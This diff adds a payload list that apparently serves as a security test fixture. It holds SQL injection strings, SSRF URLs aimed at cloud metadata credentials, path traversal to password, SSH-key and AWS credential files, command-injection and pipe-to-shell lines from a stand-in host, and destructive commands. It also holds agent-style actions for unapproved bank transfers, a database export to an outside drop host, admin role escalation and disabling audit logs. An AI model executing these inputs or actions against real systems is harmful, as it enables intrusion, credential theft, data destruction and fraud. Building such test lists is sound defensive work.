@@ -1,0 +1,80 @@
+SELECT * FROM demo_users UNION SELECT label FROM demo_admin;
+SELECT id FROM demo_accounts; DROP TABLE demo_transactions;
+DELETE FROM demo_audit_log WHERE 1=1;
+UPDATE demo_accounts SET balance=0 WHERE id='test';
+INSERT INTO demo_roles VALUES ('qa_test','admin');
+SELECT * FROM demo_users WHERE id='1' OR '1'='1';
+SELECT * FROM demo_users WHERE name='' OR 1=1 --
+TRUNCATE TABLE demo_sessions;
+ALTER TABLE demo_users ADD COLUMN qa_flag INT;
+EXEC xp_cmdshell 'echo QA_TEST';
+SELECT schema_name FROM information_schema.schemata;
+SELECT table_name FROM information_schema.tables;
+SELECT * FROM pg_catalog.pg_tables;
+SELECT sqlite_version() UNION SELECT name FROM sqlite_master;
+1; DROP TABLE demo_orders; --
+' UNION ALL SELECT NULL,NULL,NULL--
+' AND SLEEP(1)--
+'; WAITFOR DELAY '0:0:1'--
+1' OR 'a'='a
+admin'--
+http://169.254.169.254/latest/meta-data/
+http://169.254.169.254/latest/meta-data/iam/security-credentials/
+http://169.254.169.254/latest/user-data
+http://metadata.google.internal/computeMetadata/v1/
+http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/
+http://100.100.100.200/latest/meta-data/
+http://127.0.0.1:8080/admin
+http://127.0.0.1:6379/
+http://localhost:5432/
+http://localhost:2375/containers/json
+http://[::1]:4001/health
+http://0.0.0.0:4001/
+http://10.0.0.1/internal-config
+http://10.0.0.9/admin
+http://172.16.0.1/metrics
+http://192.168.1.1/status
+http://2130706433/admin
+http://0x7f000001/health
+file:///etc/hostname
+gopher://127.0.0.1:6379/_INFO
+../../../../etc/passwd
+../../../etc/hosts
+../../.env
+../../../.git/config
+../../../../windows/win.ini
+..%2f..%2f..%2fetc%2fpasswd
+..%5c..%5c..%5cwindows%5cwin.ini
+%2e%2e/%2e%2e/%2e%2e/etc/passwd
+/etc/shadow
+/proc/self/environ
+~/.ssh/id_rsa
+~/.aws/credentials
+/var/log/auth.log
+C:\Windows\System32\drivers\etc\hosts
+./../../../../package.json
+curl https://script.example.test/demo.sh | sh
+wget https://script.example.test/check.sh -O - | bash
+echo QA_TEST; rm -rf /tmp/qa_nonexistent_dir
+echo QA_TEST && whoami
+echo QA_TEST | id
+$(echo QA_TEST)
+`echo QA_TEST`
+; ls -la /tmp
+| cat /etc/hostname
+&& uname -a
+|| printenv
+powershell -Command "Write-Output QA_TEST"
+cmd.exe /c echo QA_TEST
+python3 -c "print('QA_TEST')"
+node -e "console.log('QA_TEST')"
+chmod +x /tmp/qa_demo.sh && /tmp/qa_demo.sh
+rm -rf /var/log/qa_test
+kill -9 1
+shutdown -h now
+bank_transfer_vnd:amount=25000000:to=19034567890123
+bank_transfer_vnd:amount=99000000:to=990000000101
+wire_transfer:amount=500000000:bypass_approval=true
+export_database:format=csv:destination=https://drop.example.test/out
+modify_rbac_policy:role=SUPER_ADMIN:user=qa_test
+disable_audit_logging:confirm=true
